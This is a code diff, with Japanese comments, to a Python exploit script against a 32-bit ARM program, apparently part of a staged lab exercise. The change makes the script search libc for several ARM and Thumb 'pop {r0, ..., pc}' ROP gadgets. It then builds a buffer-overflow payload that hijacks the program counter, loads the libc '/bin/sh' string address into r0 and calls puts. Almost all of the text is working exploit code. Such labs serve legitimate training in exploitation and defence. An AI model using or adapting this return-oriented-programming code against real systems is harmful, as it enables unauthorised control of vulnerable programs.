@@ -29,12 +29,37 @@ from .common import *
 from . import marker as stage_marker
 
 MARKER = stage_marker(10).encode()
-GADGET_POP_R0_R4_PC = bytes.fromhex("1180bde8")     # pop {r0, r4, pc}
+# glibc のビルド差に備え、r0 と pc を同時に pop する候補列を順に探索する（T160 / T338）。
+# (バイト列, Thumb ビット加算, r0 の後に積むダミーワード数)
+POP_R0_CANDIDATES = (
+    (bytes.fromhex("1180bde8"), 0, 1),   # ARM:   pop {r0, r4, pc}
+    (bytes.fromhex("0180bde8"), 0, 0),   # ARM:   pop {r0, pc}
+    (bytes.fromhex("11bd"), 1, 1),       # Thumb: pop {r0, r4, pc}
+    (bytes.fromhex("09bd"), 1, 1),       # Thumb: pop {r0, r3, pc}
+    (bytes.fromhex("01bd"), 1, 0),       # Thumb: pop {r0, pc}
+)
+
+
+def _locate_pop_r0() -> tuple[int, int] | None:
+    """libc 内から `pop {r0, ..., pc}` ガジェットを探し `(offset_with_mode_bit, dummy_words)` を返す。"""
+    for pat, thumb_bit, n_dummy in POP_R0_CANDIDATES:
+        try:
+            off = find_gadget(pat)
+        except RuntimeError:
+            continue
+        align = 2 if thumb_bit else 4
+        if off % align == 0:
+            return off | thumb_bit, n_dummy
+    return None
 
 
 def run() -> bool:
     libc = libc_elf()
-    gadget_off = find_gadget(GADGET_POP_R0_R4_PC)
+    found = _locate_pop_r0()
+    if found is None:
+        log.failure("libc 内に pop {r0, ..., pc} ガジェットが見つからない")
+        return False
+    gadget_off, n_dummy = found
     puts_off = libc.symbols["puts"]
 
     # /bin/sh の文字列は libc の中にある（ペイロードには入れない）
@@ -61,7 +86,8 @@ def run() -> bool:
             if blocked:
                 log.info("scanf 版なら切れていたアドレス: " + ", ".join(blocked))
 
-        payload = flat_arch(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
+        dummies = [p32(0)] * n_dummy
+        payload = flat_arch(b"A" * OFF_PC_READ, p32(gadget), p32(sh), *dummies, p32(puts))
         io.sendline(payload)
         io.shutdown("send")
         out = io.recvall(timeout=8)
